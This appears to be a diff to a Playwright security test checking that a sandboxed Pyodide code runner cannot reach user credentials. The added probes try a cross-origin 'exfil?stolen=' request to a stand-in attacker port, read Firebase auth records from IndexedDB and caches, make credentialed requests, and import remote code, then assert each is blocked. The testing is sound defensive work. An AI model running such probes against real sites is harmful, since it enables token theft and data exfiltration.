@@ -37,12 +37,65 @@ test('credential isolation: every capability probe is blocked and the attacker n
   const probes = JSON.parse(result.output.trim().split('\n').pop()!) as Record<string, string>;
   info.attach('probe-results.json', { body: JSON.stringify({ browserName, probes }, null, 2), contentType: 'application/json' });
 
-  for (const key of ['same_origin_api_with_cookie', 'cross_origin_exfil', 'indexedDB_read_auth_record', 'cache_read', 'xhr_sync_same_origin']) {
+  for (const key of ['same_origin_api_with_cookie', 'cross_origin_exfil', 'indexedDB_read_auth_record', 'cache_read', 'xhr_sync_same_origin',
+    'python_urllib_same_origin', 'python_pyodide_open_url', 'python_socket_exfil']) {
     expect(probes[key], `${key} must be blocked`).toMatch(/^BLOCKED\/ERR/);
   }
   expect(JSON.stringify(probes)).not.toMatch(/SYNTHETIC-(SESSION|REFRESH)|CACHE-SECRET|LS-SECRET/);
   expect(probes.websocket).not.toMatch(/readyState=1\b/); // never OPEN
   expect(probes.dynamic_import).not.toMatch(/resolved/);
+
+  // Browser boundary, independent of the Python guard: the ORIGINAL eight capability probes run directly in the
+  // sandbox realm (the idle standby sandbox iframe and its Pyodide worker, i.e. where the next learner run executes).
+  // Retries only cover "realm not reachable yet" (standby still booting); a reachable realm is asserted strictly.
+  const REALM_PROBE = async (skipDynamicImport: boolean) => {
+    const o: Record<string, string> = { origin: String((self as any).origin) };
+    const t = (name: string, fn: () => any) => Promise.race([
+      Promise.resolve().then(fn).then((v: any) => String(v).slice(0, 200), (e: any) => 'BLOCKED/ERR: ' + (e && e.name) + ': ' + String(e && e.message).slice(0, 90)),
+      new Promise<string>((r) => setTimeout(() => r('BLOCKED/ERR: TimeoutError: no result in 6s'), 6000)),
+    ]).then((v) => { o[name] = v; });
+    await t('same_origin_api_with_cookie', () => fetch('http://localhost:4173/api/whoami', { credentials: 'include' }).then((r) => r.text()));
+    await t('cross_origin_exfil', () => fetch('http://localhost:4174/exfil?stolen=realm', { mode: 'no-cors' }).then((r) => 'request sent, type=' + r.type));
+    await t('indexedDB_read_auth_record', () => new Promise((ok, bad) => {
+      const q = indexedDB.open('firebaseLocalStorageDb');
+      q.onsuccess = () => { const g = q.result.transaction('firebaseLocalStorage').objectStore('firebaseLocalStorage').getAll(); g.onsuccess = () => ok(JSON.stringify(g.result)); g.onerror = () => bad(g.error); };
+      q.onerror = () => bad(q.error || new Error('idb error'));
+    }));
+    // As in the original probe, a cache miss yields no data and is an error (the original awaited r.text() on None).
+    await t('cache_read', () => caches.open('synthetic-cache').then((c) => c.match('http://localhost:4173/x')).then((r) => { if (!r) throw new Error('no cached response'); return r.text(); }));
+    await t('websocket', () => { const s = new WebSocket('ws://localhost:4174/'); return new Promise((ok) => setTimeout(() => ok('WebSocket created readyState=' + s.readyState), 1500)); });
+    await t('xhr_sync_same_origin', () => { const x = new XMLHttpRequest(); x.open('GET', 'http://localhost:4173/api/whoami', false); x.withCredentials = true; x.send(); return x.responseText; });
+    await t('document_cookie', () => (typeof document !== 'undefined' ? 'document.cookie visible: ' + document.cookie : 'no document in worker'));
+    if (skipDynamicImport) o.dynamic_import = 'NOT_EXECUTED: import() in a Firefox worker crashes the page under Playwright (tooling limitation; covered in the iframe realm)';
+    else await t('dynamic_import', () => (0, eval)("import('http://localhost:4174/x.js')").then(() => 'dynamic import resolved'));
+    return o;
+  };
+  const realms = await (async () => {
+    const deadline = Date.now() + 120_000;
+    const within = <T,>(p: Promise<T>) => Promise.race([p.catch(() => null), new Promise<null>((r) => setTimeout(() => r(null), 30_000))]);
+    while (Date.now() < deadline) {
+      const frame = page.frames().find((f) => f !== page.mainFrame());
+      const worker = page.workers()[0];
+      if (frame && worker) {
+        const [inFrame, inWorker] = await Promise.all([within(frame.evaluate(REALM_PROBE, false)), within(worker.evaluate(REALM_PROBE, browserName === 'firefox'))]);
+        if (inFrame && inWorker) return { frame: inFrame, worker: inWorker };
+      }
+      await page.waitForTimeout(1000);
+    }
+    return null;
+  })();
+  expect(realms, 'the sandbox iframe and its Pyodide worker must be reachable for the boundary probes').not.toBeNull();
+  info.attach('realm-probe-results.json', { body: JSON.stringify({ browserName, ...realms }, null, 2), contentType: 'application/json' });
+  for (const [realm, rp] of Object.entries(realms!)) {
+    expect(rp.origin, `${realm} must be an opaque origin`).toBe('null');
+    for (const key of ['same_origin_api_with_cookie', 'cross_origin_exfil', 'indexedDB_read_auth_record', 'cache_read', 'xhr_sync_same_origin']) {
+      expect(rp[key], `${realm}: ${key} must be blocked`).toMatch(/^BLOCKED\/ERR/);
+    }
+    expect(JSON.stringify(rp), `${realm}: no secret may be readable`).not.toMatch(/SYNTHETIC-(SESSION|REFRESH)|CACHE-SECRET|LS-SECRET/);
+    expect(rp.websocket, `${realm}: websocket never OPEN`).not.toMatch(/readyState=1\b/);
+    expect(rp.dynamic_import, `${realm}: dynamic import never resolves`).not.toMatch(/resolved/);
+  }
+  await page.waitForTimeout(1500); // let any escaped request reach the attacker log before it is read
   expect(await attackerHits(request)).toHaveLength(0);
 });
 
